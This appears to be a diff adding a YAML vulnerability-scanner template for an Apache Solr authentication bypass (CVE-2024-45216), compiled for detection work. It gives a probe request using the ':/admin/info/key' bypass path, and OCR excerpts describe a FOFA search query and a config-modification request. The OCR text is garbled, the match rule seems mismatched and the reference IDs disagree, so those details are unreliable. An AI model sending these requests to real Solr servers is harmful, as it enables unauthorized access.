@@ -1,0 +1,120 @@
+Id:
+VulnIde: 'vuln-Tss-20564'
+Name: 'Apache Solr 身份认证绕过导致任意文件读取漏洞(CVE-2024-45216)'
+CVEId: 'CVE-2024-45216'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/solr/admin/cores:/admin/info/key?indexInfo=false&wt=json'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      GET-/solr/admin/cores:/admin/info/key?indexInfo=false&wt=json-HTTP/1.1
+    Remark: 'OCR 语料请求（图片识别，可能有误差）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      {"set-property":{"requestDispatcher.requestParsers.enableRemoteStreaming":true}}
+TestDepth: single-domain
+Verification: unverified
+Confidence: 40
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Solr 身份认证绕过导致任意文件读取漏洞(CVE-2024-45216)
+  【文章摘要】Fofa语法app=&quot;APACHE-Solr&quot;漏洞POC利用:/admin/info/key绕过身份验证，获取core名称修改 core 配置POST /solr/core名称/config:/admin/info/key HTTP/1.1Host: SolrAuth: testContent...
+  【文章关键词】Apache Solr 身份认证绕过导致任意文件读取漏洞(CVE-2024-45216)
+  
+  【复现要点（OCR 语料节选，联合文章上下文判读）】
+  --- img 1743598210523272.png ---
+  Request
+  数据包扫描
+  美化
+  热加载
+  构造请求
+  Responses
+  5367bytes/195ms
+  美化
+  编码√
+  请输入定位响应
+  GET-/solr/admin/cores:/admin/info/key?indexInfo=false&wt=json-HTTP/1.1
+  HTTP/1.1-200-0K
+  Host
+  Content-Security-Policy:-default-src-'none';-base-uri-'none';-connect-src-'self';
+  SolrAuth: test
+  form-action-'self';·font-src-'self';·frame-ancestors-'none';·img-src-'self'; media-src"
+  'self';·style-src·'self'.'unsafe-inline';·script-src-'self';-worker-src-'self';
+  E
+  X-Content-Type-Options: nosniff
+  X-Frame-Options:-SAMEORIGIN
+  X-XSS-Protection:·1;-mode=block
+  Content-Type: application/json;charset=utf-8
+  Content-Length: 5622
+  "responseHeader":
+  
+  【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+  【语料来源】xsssql 图片 OCR（xsssql/aid-40748）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=140748
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Solr 身份认证绕过导致任意文件读取漏洞(CVE-2024-45216)
+    Description: |
+      【语料描述】Apache Solr 身份认证绕过导致任意文件读取漏洞(CVE-2024-45216)
+      【文章摘要】Fofa语法app=&quot;APACHE-Solr&quot;漏洞POC利用:/admin/info/key绕过身份验证，获取core名称修改 core 配置POST /solr/core名称/config:/admin/info/key HTTP/1.1Host: SolrAuth: testContent...
+      【文章关键词】Apache Solr 身份认证绕过导致任意文件读取漏洞(CVE-2024-45216)
+      
+      【复现要点（OCR 语料节选，联合文章上下文判读）】
+      --- img 1743598210523272.png ---
+      Request
+      数据包扫描
+      美化
+      热加载
+      构造请求
+      Responses
+      5367bytes/195ms
+      美化
+      编码√
+      请输入定位响应
+      GET-/solr/admin/cores:/admin/info/key?indexInfo=false&wt=json-HTTP/1.1
+      HTTP/1.1-200-0K
+      Host
+      Content-Security-Policy:-default-src-'none';-base-uri-'none';-connect-src-'self';
+      SolrAuth: test
+      form-action-'self';·font-src-'self';·frame-ancestors-'none';·img-src-'self'; media-src"
+      'self';·style-src·'self'.'unsafe-inline';·script-src-'self';-worker-src-'self';
+      E
+      X-Content-Type-Options: nosniff
+      X-Frame-Options:-SAMEORIGIN
+      X-XSS-Protection:·1;-mode=block
+      Content-Type: application/json;charset=utf-8
+      Content-Length: 5622
+      "responseHeader":
+      
+      【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+      【语料来源】xsssql 图片 OCR（xsssql/aid-40748）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-40748, OCR)
+    Description: |
+      [Corpus-OCR] Arbitrary File Read / Path Traversal (xsssql aid-40748). Probe request and match features are recovered via OCR from corpus screenshots; OCR errors are possible, treat results as low-confidence.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
